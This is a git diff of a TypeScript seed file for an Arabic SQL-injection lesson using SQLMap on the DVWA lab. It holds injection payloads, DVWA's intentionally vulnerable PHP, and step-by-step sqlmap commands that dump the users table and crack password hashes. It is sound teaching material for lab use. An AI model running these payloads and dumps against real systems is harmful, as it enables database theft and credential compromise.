@@ -1,5 +1,5 @@
 export interface LessonContentSeed {
-  type: 'heading' | 'text' | 'code' | 'image' | 'link' | 'quote' | 'info' | 'deepdive'
+  type: 'heading' | 'text' | 'code' | 'image' | 'link' | 'quote' | 'info' | 'table' | 'deepdive'
   heading?: 'H2' | 'H3'
   content?: string
   code?: string
@@ -11,16 +11,22 @@ export interface LessonContentSeed {
 }
 
 export const SQLI_LESSON_MARKER = 'SQL Injection مع SQLMap على DVWA'
-export const SQLI_DEEPDIVE_MARKER = 'UNION-Based SQL Injection'
+
+function makeTable(title: string | undefined, headers: string[], rows: string[][]): Omit<LessonContentSeed, 'order'> {
+  return {
+    type: 'table',
+    content: JSON.stringify({ title, headers, rows }),
+  }
+}
 
 const unionDeepDive = {
   badge: 'شرح تفاعلي مفصل',
   buttonLabel: 'ما هو UNION-Based SQL Injection؟',
-  buttonHint: "اضغط لتفكيك ' UNION SELECT 1,2-- - خطوة بخطوة + أمثلة بصرية + اختبار سريع",
+  buttonHint: "اضغط لتفكيك `' UNION SELECT 1,2-- -` خطوة بخطوة + أمثلة بصرية + اختبار سريع",
   title: 'فهم UNION-Based SQL Injection خطوة بخطوة',
   expression: "' UNION SELECT 1,2-- -",
   intro:
-    'هذا التعبير هو مثال على UNION-Based SQL Injection، وهي تقنية تستغل إمكانية دمج نتائج استعلامين باستخدام UNION. خلينا نفككه خطوة بخطوة.',
+    'هذا التعبير هو مثال على `UNION-Based SQL Injection`، وهي تقنية تستغل إمكانية دمج نتائج استعلامين باستخدام `UNION`. خلينا نفككه خطوة بخطوة.',
   sections: [
     {
       title: '1. شرح أجزاء التعبير',
@@ -29,12 +35,12 @@ const unionDeepDive = {
           kind: 'table',
           headers: ['الجزء', 'وظيفته'],
           rows: [
-            ["'", 'محاولة إغلاق النص الحالي في SQL'],
-            ['UNION', 'دمج نتائج استعلامين'],
-            ['SELECT', 'استخراج قيم أو بيانات'],
-            ['1,2', 'إرجاع عمودين تجريبيين'],
-            ['--', 'بدء تعليق SQL في بعض قواعد البيانات'],
-            ['-', 'مسافة أو محرف إضافي للتعامل مع صيغة التعليق'],
+            ["`'`", 'محاولة إغلاق النص الحالي في `SQL`'],
+            ['`UNION`', 'دمج نتائج استعلامين'],
+            ['`SELECT`', 'استخراج قيم أو بيانات'],
+            ['`1,2`', 'إرجاع عمودين تجريبيين'],
+            ['`--`', 'بدء تعليق `SQL` في بعض قواعد البيانات'],
+            ['`-`', 'مسافة أو محرف إضافي للتعامل مع صيغة التعليق'],
           ],
         },
       ],
@@ -76,7 +82,7 @@ SELECT 1,2;`,
           items: [
             'الاستعلام الأول يرجع عمودين.',
             'الاستعلام الثاني يرجع عمودين.',
-            'UNION يدمج النتائج معاً.',
+            'كلمة `UNION` تدمج النتائج معاً.',
           ],
         },
         {
@@ -96,7 +102,7 @@ SELECT 1,2;`,
               rows: [['1', '2']],
             },
             {
-              title: 'دمج النتائج بـ UNION',
+              title: 'دمج النتائج بـ `UNION`',
               headers: ['id', 'username'],
               rows: [
                 ['1', 'ahmed'],
@@ -110,7 +116,7 @@ SELECT 1,2;`,
       ],
     },
     {
-      title: '3. لماذا نستخدم SELECT 1,2؟',
+      title: '3. لماذا نستخدم `SELECT 1,2`؟',
       items: [
         {
           kind: 'text',
@@ -120,15 +126,15 @@ SELECT 1,2;`,
           kind: 'code',
           language: 'sql',
           label: 'أمثلة عدد الأعمدة',
-          code: `SELECT 1;       -- يرجع عموداً واحداً
-SELECT 1,2;     -- يرجع عمودين
-SELECT 1,2,3;   -- يرجع ثلاثة أعمدة`,
+          code: `SELECT 1;       -- returns 1 column
+SELECT 1,2;     -- returns 2 columns
+SELECT 1,2,3;   -- returns 3 columns`,
         },
         {
           kind: 'callout',
           tone: 'warning',
           title: 'قاعدة مهمة',
-          text: 'يجب أن يتساوى عدد الأعمدة في الاستعلامين عند استخدام UNION، ويجب أن تكون أنواع البيانات في الأعمدة المتقابلة متوافقة.',
+          text: 'يجب أن يتساوى عدد الأعمدة في الاستعلامين عند استخدام `UNION`، ويجب أن تكون أنواع البيانات في الأعمدة المتقابلة متوافقة.',
         },
       ],
     },
@@ -150,21 +156,21 @@ SELECT 1,2,3;`,
           kind: 'callout',
           tone: 'danger',
           title: 'SQL Error',
-          text: 'لأن الاستعلام الأول يرجع عمودين (id, username)، بينما الثاني يرجع ثلاثة أعمدة (1, 2, 3).',
+          text: 'لأن الاستعلام الأول يرجع عمودين (`id`, `username`)، بينما الثاني يرجع ثلاثة أعمدة (`1, 2, 3`).',
         },
       ],
     },
   ],
   quiz: {
     title: '5. اختبار فهمك',
-    question: 'إذا كان الاستعلام الأصلي التالي، فكم عدد القيم المطلوبة في استعلام UNION حتى يتوافق معه؟',
+    question: 'إذا كان الاستعلام الأصلي التالي، فكم عدد القيم المطلوبة في استعلام `UNION` حتى يتوافق معه؟',
     code: `SELECT id, username, email
 FROM users;`,
     language: 'sql',
     options: ['قيمة واحدة', 'قيمتان', 'ثلاث قيم', 'أربع قيم'],
     correctIndex: 2,
     explanation:
-      'الاستعلام الأصلي يُرجع 3 أعمدة (id, username, email)، لذلك يجب أن يُرجع استعلام UNION أيضاً 3 قيم (مثل: UNION SELECT 1,2,3-- -) حتى لا يحدث SQL Error.',
+      'الاستعلام الأصلي يُرجع 3 أعمدة (`id`, `username`, `email`)، لذلك يجب أن يُرجع استعلام `UNION` أيضاً 3 قيم مثل `UNION SELECT 1,2,3-- -` حتى لا يحدث `SQL Error`.',
   },
 }
 
@@ -174,149 +180,109 @@ const blocks: Omit<LessonContentSeed, 'order'>[] = [
   {
     type: 'info',
     content:
-      '⚠️ تنبيه قانوني مهم: هذا الدرس للأغراض التعليمية فقط على بيئات مختبرية قانونية (مثل DVWA). الاختراق بدون إذن مسبق جريمة يعاقب عليها القانون.',
+      'تنبيه قانوني مهم: هذا الدرس للأغراض التعليمية فقط على بيئات مختبرية قانونية مثل `DVWA`. الاختراق بدون إذن مسبق جريمة يعاقب عليها القانون.',
   },
 
   // Part 1: Fundamentals
   { type: 'heading', heading: 'H2', content: 'الجزء الأول: المفاهيم الأساسية' },
-  { type: 'heading', heading: 'H3', content: 'ما هو SQL Injection؟' },
+  { type: 'heading', heading: 'H3', content: 'ما هو `SQL Injection`؟' },
   {
     type: 'text',
     content:
-      'ثغرة SQL Injection (حقن SQL) تحدث عندما يتم تمرير مدخلات المستخدم مباشرة إلى استعلام قاعدة البيانات دون تصفية أو استخدام Prepared Statements، مما يسمح للمهاجم بتعديل منطق الاستعلام.',
+      'ثغرة `SQL Injection` (حقن `SQL`) تحدث عندما تُمرَّر مدخلات المستخدم مباشرة إلى استعلام قاعدة البيانات دون تصفية أو استخدام `Prepared Statements`، مما يسمح للمهاجم بتعديل منطق الاستعلام.',
   },
   {
     type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────────────────────────────────────────────┐
-│                     SQL INJECTION                               │
-├─────────────────────────────────────────────────────────────────┤
-│                                                                 │
-│   المستخدم ──► إدخال خبيث ──► التطبيق ──► قاعدة البيانات       │
-│                                                                 │
-│   بدلاً من: SELECT * FROM users WHERE id = '1'                  │
-│   يصبح:    SELECT * FROM users WHERE id = '1' OR '1'='1'        │
-│                                                                 │
-└─────────────────────────────────────────────────────────────────┘`,
+    language: 'sql',
+    code: `-- Normal query
+SELECT * FROM users WHERE id = '1';
+
+-- Injected query
+SELECT * FROM users WHERE id = '1' OR '1'='1';`,
   },
-  { type: 'heading', heading: 'H3', content: 'أنواع SQL Injection' },
-  {
-    type: 'code',
-    language: 'text',
-    code: `┌────────────────────────────────────────────────────────────────┐
-│                    أنواع SQL Injection                         │
-├────────────────────┬───────────────────────────────────────────┤
-│ In-Band SQLi       │ النتائج تظهر مباشرة في الصفحة             │
-│   ├── Error-based  │ استغلال رسائل الخطأ                       │
-│   └── Union-based  │ دمج استعلامات باستخدام UNION              │
-├────────────────────┼───────────────────────────────────────────┤
-│ Blind SQLi         │ لا تظهر نتائج مباشرة                      │
-│   ├── Boolean      │ بناءً على True/False                      │
-│   └── Time-based   │ بناءً على تأخير الاستجابة                 │
-├────────────────────┼───────────────────────────────────────────┤
-│ Out-of-Band SQLi   │ استخدام قنوات خارجية (DNS, HTTP)          │
-└────────────────────┴───────────────────────────────────────────┘`,
-  },
+  { type: 'heading', heading: 'H3', content: 'أنواع `SQL Injection`' },
+  makeTable('تصنيف أنواع حقن SQL', ['النوع', 'النوع الفرعي', 'طريقة العمل'], [
+    ['`In-Band SQLi`', '`Error-based`', 'النتائج تظهر مباشرة عبر رسائل خطأ قاعدة البيانات'],
+    ['`In-Band SQLi`', '`Union-based`', 'دمج استعلامات إضافية باستخدام `UNION` لإظهار النتائج'],
+    ['`Blind SQLi`', '`Boolean-based`', 'لا تظهر نتائج مباشرة؛ يُستدل بالفرق بين `True` و `False`'],
+    ['`Blind SQLi`', '`Time-based`', 'لا تظهر نتائج مباشرة؛ يُستدل عبر تأخير وقت الاستجابة'],
+    ['`Out-of-Band SQLi`', '—', 'استخراج البيانات عبر قنوات خارجية مثل `DNS` أو `HTTP`'],
+  ]),
 
   // Part 2: SQLMap
-  { type: 'heading', heading: 'H2', content: 'الجزء الثاني: أداة SQLMap' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الثاني: أداة `SQLMap`' },
   {
-    type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────────────────────────────────────────────┐
-│                        SQLMap                                   │
-├─────────────────────────────────────────────────────────────────┤
-│  • أداة مفتوحة المصدر لاختبار SQL Injection تلقائياً            │
-│  • مكتوبة بلغة Python                                           │
-│  • تدعم جميع أنواع قواعد البيانات الشائعة                       │
-│  • تدعم جميع تقنيات SQL Injection                               │
-│  • قادرة على استخراج البيانات، والوصول لنظام الملفات            │
-└─────────────────────────────────────────────────────────────────┘`,
+    type: 'text',
+    content:
+      '• أداة مفتوحة المصدر لاختبار واستغلال `SQL Injection` تلقائياً.\n• مكتوبة بلغة `Python` وتدعم جميع قواعد البيانات الشائعة.\n• تدعم جميع تقنيات الحقن واستخراج البيانات والوصول إلى نظام الملفات.',
   },
-  { type: 'heading', heading: 'H3', content: 'تثبيت وتحديث SQLMap' },
+  { type: 'heading', heading: 'H3', content: 'تثبيت وتحديث `SQLMap`' },
   {
     type: 'code',
     language: 'bash',
-    code: `# على Kali Linux (مثبتة مسبقاً)
+    code: `# On Kali Linux (pre-installed)
 sqlmap --version
 
-# التثبيت اليدوي
+# Manual installation
 git clone https://github.com/sqlmapproject/sqlmap.git
 cd sqlmap
 python3 sqlmap.py --version
 
-# على أي توزيعة Linux
+# On Debian / Ubuntu
 sudo apt install sqlmap
 
-# التحديث
+# Update
 sqlmap --update`,
   },
   { type: 'heading', heading: 'H3', content: 'البنية الأساسية للأمر' },
   {
     type: 'code',
     language: 'bash',
-    code: `# البنية العامة
-sqlmap -u "URL" [خيارات]
+    code: `# General syntax
+sqlmap -u "URL" [options]
 
-# مثال: عرض قواعد البيانات
+# Example: list databases
 sqlmap -u "http://target.com/page.php?id=1" --dbs`,
   },
 
   // Part 3: DVWA Setup
-  { type: 'heading', heading: 'H2', content: 'الجزء الثالث: إعداد بيئة DVWA' },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 1: تشغيل DVWA' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الثالث: إعداد بيئة `DVWA`' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 1: تشغيل `DVWA`' },
   {
     type: 'code',
     language: 'bash',
-    code: `# باستخدام Docker (أسهل طريقة)
+    code: `# Using Docker (easiest)
 docker pull vulnerables/web-dvwa
 docker run -d -p 80:80 vulnerables/web-dvwa
 
-# أو باستخدام XAMPP:
-# انسخ مجلد DVWA إلى htdocs ثم افتح http://localhost/dvwa`,
+# Or using XAMPP:
+# Copy DVWA folder into htdocs then open http://localhost/dvwa`,
   },
   { type: 'heading', heading: 'H3', content: 'الخطوة 2: إعداد قاعدة البيانات' },
   {
-    type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────────────────────────────────────────────┐
-│ 1. افتح المتصفح: http://localhost/dvwa                          │
-│ 2. سجل الدخول: admin / password                                 │
-│ 3. اذهب إلى: DVWA Security                                      │
-│ 4. اختر المستوى المطلوب (Low / Medium / High)                   │
-│ 5. اذهب إلى: Setup/Reset DB                                     │
-│ 6. اضغط: Create/Reset Database                                  │
-└─────────────────────────────────────────────────────────────────┘`,
+    type: 'text',
+    content:
+      '1. افتح المتصفح على الرابط: `http://localhost/dvwa`\n2. سجّل الدخول بالبيانات الافتراضية: `admin` / `password`\n3. اذهب إلى `DVWA Security` واختر المستوى المطلوب (`Low` / `Medium` / `High`)\n4. اذهب إلى `Setup / Reset DB`\n5. اضغط زر `Create / Reset Database`',
   },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 3: الحصول على Cookie' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 3: الحصول على `Cookie`' },
   {
-    type: 'code',
-    language: 'text',
-    code: `الطريقة 1: من أدوات المطور (F12)
-─────────────────────────────────
-1. افتح DevTools (F12)
-2. اذهب إلى Application > Cookies
-3. انسخ قيمة PHPSESSID و security
-
-الطريقة 2: باستخدام Burp Suite
-──────────────────────────────
-1. اضبط Proxy
-2. التقط أي طلب
-3. انسخ Cookie من الـ Headers`,
+    type: 'text',
+    content:
+      '• الطريقة الأولى (من أدوات المطور `F12`): افتح `Application` ثم `Cookies` وانسخ قيمتي `PHPSESSID` و `security`.\n• الطريقة الثانية (باستخدام `Burp Suite`): اضبط الـ `Proxy` والتقط أي طلب ثم انسخ سطر `Cookie` من الـ `Headers`.',
   },
 
   // Part 4: Low Level
-  { type: 'heading', heading: 'H2', content: 'الجزء الرابع: المستوى المنخفض (Low)' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الرابع: المستوى المنخفض `Low`' },
   { type: 'heading', heading: 'H3', content: 'فهم الكود المصدري' },
   {
     type: 'code',
     language: 'php',
     code: `<?php
-// الكود الضعيف - المستوى Low
+// Vulnerable code - Low level
 if( isset( $_REQUEST[ 'id' ] ) ) {
     $id = $_REQUEST[ 'id' ];
 
-    // لا يوجد أي تصفية أو حماية!
+    // No sanitization or protection!
     $query  = "SELECT first_name, last_name FROM users WHERE user_id = '$id';";
     $result = mysqli_query($GLOBALS["___mysqli_ston"], $query);
 
@@ -330,28 +296,22 @@ if( isset( $_REQUEST[ 'id' ] ) ) {
   },
   { type: 'heading', heading: 'H3', content: 'نقاط الضعف في الكود' },
   {
-    type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────────────────────────────────────────────┐
-│                    نقاط الضعف - Low Level                       │
-├─────────────────────────────────────────────────────────────────┤
-│ ❌ لا يوجد Input Validation                                     │
-│ ❌ لا يوجد Prepared Statements                                  │
-│ ❌ لا يوجد Escaping للمدخلات                                    │
-│ ❌ الاستعلام يُبنى مباشرة من مدخلات المستخدم                    │
-└─────────────────────────────────────────────────────────────────┘`,
-  },
-  { type: 'heading', heading: 'H3', content: 'الاختبار اليدوي أولاً' },
-  {
     type: 'text',
     content:
-      "1. اختبار أساسي — الإدخال: 1 ← النتيجة: تظهر بيانات المستخدم رقم 1 ✓\n2. اختبار الاقتباس — الإدخال: 1' ← النتيجة: خطأ SQL (دليل على وجود الثغرة) ✓\n3. اختبار Boolean — الإدخال: 1' OR '1'='1 ← النتيجة: تظهر جميع المستخدمين ✓\n4. اختبار UNION — الإدخال: 1' UNION SELECT 1,2-- - ← النتيجة: تظهر 1 و 2 ✓",
+      '• لا يوجد `Input Validation` للتحقق من نوع المدخلات.\n• لا يوجد `Prepared Statements` لفصل الكود عن البيانات.\n• لا يوجد `Escaping` للمدخلات.\n• الاستعلام يُبنى مباشرة من مدخلات المستخدم.',
   },
+  { type: 'heading', heading: 'H3', content: 'الاختبار اليدوي أولاً' },
+  makeTable('نتائج الاختبارات اليدوية على المستوى Low', ['#', 'نوع الاختبار', 'القيمة المُدخلة', 'النتيجة'], [
+    ['1', 'اختبار أساسي', '`1`', 'تظهر بيانات المستخدم رقم `1`'],
+    ['2', 'اختبار الاقتباس', "`1'`", 'يظهر خطأ `SQL` (دليل على وجود الثغرة)'],
+    ['3', 'اختبار `Boolean`', "`1' OR '1'='1`", 'تظهر جميع المستخدمين في الجدول'],
+    ['4', 'اختبار `UNION`', "`1' UNION SELECT 1,2-- -`", 'تظهر القيمتان `1` و `2` في الصفحة'],
+  ]),
   {
     type: 'deepdive',
     content: JSON.stringify(unionDeepDive),
   },
-  { type: 'heading', heading: 'H3', content: 'هجوم SQLMap على Low — الخطوة 1: اكتشاف الثغرة' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 1: اكتشاف الثغرة باستخدام `SQLMap`' },
   {
     type: 'code',
     language: 'bash',
@@ -359,32 +319,27 @@ if( isset( $_REQUEST[ 'id' ] ) ) {
        --cookie="PHPSESSID=12a55a6f93f2d1ba0a2ee1f0d8b32c43;security=low" \\
        --batch`,
   },
-  {
-    type: 'code',
-    language: 'text',
-    code: `شرح الخيارات الأساسية:
-┌──────────────────┬──────────────────────────────────────────────┐
-│ -u               │ الرابط المستهدف مع البارامتر                 │
-│ --cookie         │ ملفات الكوكيز للجلسة (مهم للمصادقة)          │
-│ --batch          │ الإجابة التلقائية على جميع الأسئلة           │
-│ --flush-session  │ تجاهل نتائج الجلسة المخزنة سابقاً            │
-└──────────────────┴──────────────────────────────────────────────┘`,
-  },
+  makeTable('شرح الخيارات الأساسية', ['الخيار', 'الوظيفة'], [
+    ['`-u`', 'الرابط المستهدف مع البارامتر'],
+    ['`--cookie`', 'ملفات الكوكيز للجلسة (ضروري للصفحات المحمية بتسجيل دخول)'],
+    ['`--batch`', 'الإجابة التلقائية على جميع الأسئلة'],
+    ['`--flush-session`', 'تجاهل نتائج الجلسة المخزنة سابقاً'],
+  ]),
   {
     type: 'image',
     imageUrl: '/images/sqli/low-detect.png',
-    content: 'نتيجة اكتشاف الثغرة باستخدام SQLMap على المستوى Low',
+    content: 'نتيجة اكتشاف الثغرة باستخدام `SQLMap` على المستوى `Low`.',
   },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 2: استخراج قواعد البيانات (--dbs)' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 2: استخراج قواعد البيانات' },
   {
     type: 'code',
     language: 'bash',
-    code: `# عرض جميع قواعد البيانات
+    code: `# List all databases
 sqlmap -u "http://192.168.1.5/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#" \\
        --cookie="PHPSESSID=12a55a6f93f2d1ba0a2ee1f0d8b32c43;security=low" \\
        --dbs
 
-# مع مسح الجلسة السابقة
+# With session flush
 sqlmap -u "http://192.168.220.128/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
        --cookie="PHPSESSID=bd045709e04ece448011f761ba6b99ac;security=low" \\
        --flush-session --dbs`,
@@ -392,18 +347,18 @@ sqlmap -u "http://192.168.220.128/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit"
   {
     type: 'image',
     imageUrl: '/images/sqli/low-dbs.png',
-    content: 'قواعد البيانات المستخرجة باستخدام خيار --dbs',
+    content: 'قواعد البيانات المستخرجة باستخدام خيار `--dbs`.',
   },
   {
     type: 'info',
     content:
-      'تسلسل تصعيد الهجوم بعد الحصول على اسم قاعدة البيانات: 1) --tables -D dvwa لعرض الجداول، 2) --columns -D dvwa -T users لعرض الأعمدة، 3) --dump -D dvwa -T users لسحب البيانات.',
+      'تسلسل تصعيد الهجوم بعد الحصول على اسم قاعدة البيانات:\n1. عرض الجداول: `--tables -D dvwa`\n2. عرض الأعمدة: `--columns -D dvwa -T users`\n3. سحب البيانات: `--dump -D dvwa -T users`',
   },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 3: استخراج الجداول (--tables)' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 3: استخراج الجداول' },
   {
     type: 'code',
     language: 'bash',
-    code: `# عرض جداول قاعدة بيانات dvwa
+    code: `# List tables inside dvwa database
 sqlmap -u "http://192.168.220.131/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
        --cookie="PHPSESSID=2171d30dbc8af69a49ce76159dcae15b;security=low" \\
        --flush-session --tables -D dvwa --batch`,
@@ -411,13 +366,13 @@ sqlmap -u "http://192.168.220.131/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit"
   {
     type: 'image',
     imageUrl: '/images/sqli/low-tables.png',
-    content: 'الجداول الموجودة داخل قاعدة بيانات dvwa',
+    content: 'الجداول الموجودة داخل قاعدة بيانات `dvwa`.',
   },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 4: استخراج الأعمدة (--columns)' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 4: استخراج الأعمدة' },
   {
     type: 'code',
     language: 'bash',
-    code: `# عرض أعمدة جدول users
+    code: `# List columns inside users table
 sqlmap -u "http://192.168.220.128/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#" \\
        --cookie="PHPSESSID=bd045709e04ece448011f761ba6b99ac;security=low" \\
        -D dvwa -T users --columns`,
@@ -425,13 +380,13 @@ sqlmap -u "http://192.168.220.128/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#
   {
     type: 'image',
     imageUrl: '/images/sqli/low-columns.png',
-    content: 'الأعمدة الموجودة داخل جدول users',
+    content: 'الأعمدة الموجودة داخل جدول `users`.',
   },
-  { type: 'heading', heading: 'H3', content: 'الخطوة 5: استخراج البيانات وكسر الهاش (--dump)' },
+  { type: 'heading', heading: 'H3', content: 'الخطوة 5: استخراج البيانات وكسر الهاش' },
   {
     type: 'code',
     language: 'bash',
-    code: `# استخراج أسماء المستخدمين وكلمات المرور
+    code: `# Dump usernames and password hashes
 sqlmap -u "http://192.168.220.168/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#" \\
        --cookie="PHPSESSID=bd045709e04ece448011f761ba6b99ac;security=low" \\
        -D dvwa -T users -C user,password --dump`,
@@ -439,12 +394,12 @@ sqlmap -u "http://192.168.220.168/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#
   {
     type: 'image',
     imageUrl: '/images/sqli/low-dump.png',
-    content: 'استخراج أسماء المستخدمين وتجزئات كلمات المرور (Hashes)',
+    content: 'استخراج أسماء المستخدمين وتجزئات كلمات المرور (`Hashes`).',
   },
   {
     type: 'text',
     content:
-      'لفك الهاش وتحويله إلى كلمات مرور نصية، يمكن السماح لـ SQLMap باستخدام القاموس الافتراضي عبر الضغط على Enter عند ظهور السؤال التالي:',
+      'لفك الهاش وتحويله إلى كلمات مرور نصية، اسمح لأداة `SQLMap` باستخدام القاموس الافتراضي بالضغط على `Enter` عند ظهور الرسالة التالية:',
   },
   {
     type: 'code',
@@ -454,13 +409,13 @@ sqlmap -u "http://192.168.220.168/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#
   {
     type: 'image',
     imageUrl: '/images/sqli/low-cracked.png',
-    content: 'كشف كلمات المرور بعد فك الهاش باستخدام قاموس SQLMap',
+    content: 'كشف كلمات المرور بعد فك الهاش باستخدام قاموس `SQLMap`.',
   },
-  { type: 'heading', heading: 'H3', content: 'أمر شامل للمستوى Low وكسر هاش فردي' },
+  { type: 'heading', heading: 'H3', content: 'أمر شامل للمستوى `Low` وكسر هاش فردي' },
   {
     type: 'code',
     language: 'bash',
-    code: `# أمر واحد للحصول على كل شيء من جدول users
+    code: `# One-line dump for users table
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
        --cookie="PHPSESSID=abc123; security=low" \\
        -D dvwa -T users --dump --batch --threads=5`,
@@ -468,21 +423,21 @@ sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
   {
     type: 'image',
     imageUrl: '/images/sqli/low-hash-crack.png',
-    content: 'مثال لكسر هاش كلمة مرور بشكل فردي',
+    content: 'مثال لكسر هاش كلمة مرور بشكل فردي.',
   },
 
   // Part 5: Medium Level
-  { type: 'heading', heading: 'H2', content: 'الجزء الخامس: المستوى المتوسط (Medium)' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الخامس: المستوى المتوسط `Medium`' },
   { type: 'heading', heading: 'H3', content: 'فهم الكود المصدري' },
   {
     type: 'code',
     language: 'php',
     code: `<?php
-// الكود - المستوى Medium
+// Medium level code
 if( isset( $_POST[ 'id' ] ) ) {
     $id = $_POST[ 'id' ];
 
-    // محاولة حماية باستخدام mysqli_real_escape_string
+    // Attempted protection with mysqli_real_escape_string
     $id = mysqli_real_escape_string($GLOBALS["___mysqli_ston"], $id);
 
     $query  = "SELECT first_name, last_name FROM users WHERE user_id = $id;";
@@ -496,48 +451,44 @@ if( isset( $_POST[ 'id' ] ) ) {
 }
 ?>`,
   },
-  { type: 'heading', heading: 'H3', content: 'الفروقات عن Low ولماذا لا تزال الثغرة موجودة؟' },
+  makeTable('الفروقات عن المستوى Low', ['التغيير', 'التفصيل'], [
+    ['طريقة الطلب', 'استخدام `POST` بدلاً من `GET`'],
+    ['محاولة التصفية', 'استخدام دالة `mysqli_real_escape_string`'],
+    ['بناء الاستعلام', 'عدم وجود علامات اقتباس حول `$id` لأنه رقم'],
+    ['واجهة الإدخال', 'استخدام قائمة منسدلة `Dropdown`'],
+  ]),
   {
-    type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────────────────────────────────────────────┐
-│                 الفروقات - Medium Level                         │
-├─────────────────────────────────────────────────────────────────┤
-│ 📌 تغيير 1: استخدام POST بدلاً من GET                           │
-│ 📌 تغيير 2: استخدام mysqli_real_escape_string                   │
-│ 📌 تغيير 3: عدم وجود علامات اقتباس حول $id                      │
-│ 📌 تغيير 4: استخدام قائمة منسدلة (dropdown)                     │
-├─────────────────────────────────────────────────────────────────┤
-│ ⚠️  لكن: الثغرة لا تزال موجودة لأن $id رقم بدون quotes!         │
-└─────────────────────────────────────────────────────────────────┘`,
+    type: 'text',
+    content:
+      'رغم هذه التغييرات، لا تزال الثغرة موجودة لأن المتغير `$id` يُمرَّر كرقم بدون علامات اقتباس، وبالتالي يمكن الحقن مباشرة دون الحاجة لإغلاق اقتباس.',
   },
   {
     type: 'code',
     language: 'sql',
-    code: `-- الاستعلام:
+    code: `-- Original query
 SELECT first_name, last_name FROM users WHERE user_id = $id;
 
--- لا توجد علامات اقتباس حول $id، لذلك يمكن الحقن بدون إغلاق اقتباس:
--- إدخال: 1 OR 1=1
--- يصبح:  SELECT first_name, last_name FROM users WHERE user_id = 1 OR 1=1;`,
+-- Input: 1 OR 1=1
+-- Becomes:
+SELECT first_name, last_name FROM users WHERE user_id = 1 OR 1=1;`,
   },
-  { type: 'heading', heading: 'H3', content: 'هجوم SQLMap على Medium باستخدام --data أو ملف Burp' },
+  { type: 'heading', heading: 'H3', content: 'هجوم `SQLMap` على `Medium`' },
   {
     type: 'code',
     language: 'bash',
-    code: `# الطريقة 1: استخدام --data للـ POST
+    code: `# Step 1: List databases using --data for POST
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/" \\
        --cookie="PHPSESSID=abc123; security=medium" \\
        --data="id=1&Submit=Submit" \\
        --dbs --batch
 
-# الخطوة 2: استخراج الجداول
+# Step 2: List tables
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/" \\
        --cookie="PHPSESSID=abc123; security=medium" \\
        --data="id=1&Submit=Submit" \\
        -D dvwa --tables --batch
 
-# الخطوة 3: استخراج البيانات
+# Step 3: Dump users table
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/" \\
        --cookie="PHPSESSID=abc123; security=medium" \\
        --data="id=1&Submit=Submit" \\
@@ -546,7 +497,7 @@ sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/" \\
   {
     type: 'code',
     language: 'http',
-    code: `# الطريقة 2: احفظ الطلب من Burp Suite في ملف request.txt ثم شغّله بـ -r
+    code: `# Method 2: save request from Burp Suite as request.txt
 POST /dvwa/vulnerabilities/sqli/ HTTP/1.1
 Host: localhost
 Cookie: PHPSESSID=abc123; security=medium
@@ -563,21 +514,21 @@ id=1&Submit=Submit`,
   {
     type: 'info',
     content:
-      'القوائم المنسدلة (Dropdowns) ليست حماية حقيقية! يمكن تجاوزها بتعديل الطلب عبر Burp Suite أو curl أو مباشرة باستخدام SQLMap. خيارات إضافية مفيدة: --data (بيانات POST)، -p (تحديد البارامتر)، --method (تحديد GET/POST).',
+      'القوائم المنسدلة (`Dropdowns`) ليست حماية حقيقية! يمكن تجاوزها بتعديل الطلب عبر `Burp Suite` أو `curl` أو مباشرة باستخدام `SQLMap`.\nخيارات مفيدة: `--data` لبيانات `POST`، و `-p` لتحديد البارامتر المستهدف، و `--method` لتحديد نوع الطلب.',
   },
 
   // Part 6: High Level
-  { type: 'heading', heading: 'H2', content: 'الجزء السادس: المستوى العالي (High)' },
+  { type: 'heading', heading: 'H2', content: 'الجزء السادس: المستوى العالي `High`' },
   { type: 'heading', heading: 'H3', content: 'فهم الكود المصدري وآلية العمل' },
   {
     type: 'code',
     language: 'php',
     code: `<?php
-// الكود - المستوى High
+// High level code
 if( isset( $_SESSION[ 'id' ] ) ) {
     $id = $_SESSION[ 'id' ];
 
-    // استخدام LIMIT 1 للحد من النتائج
+    // Uses LIMIT 1 to restrict returned rows
     $query  = "SELECT first_name, last_name FROM users WHERE user_id = '$id' LIMIT 1;";
     $result = mysqli_query($GLOBALS["___mysqli_ston"], $query);
 
@@ -590,36 +541,32 @@ if( isset( $_SESSION[ 'id' ] ) ) {
 ?>`,
   },
   {
-    type: 'code',
-    language: 'text',
-    code: `الفروقات والتحدي في High Level:
-• الإدخال في صفحة منفصلة (session-input.php) والعرض في الصفحة الرئيسية
-• البيانات تُخزن في Session وتُقرأ لاحقاً
-• يُستخدم LIMIT 1 للحد من عدد الصفوف المُرجَعة
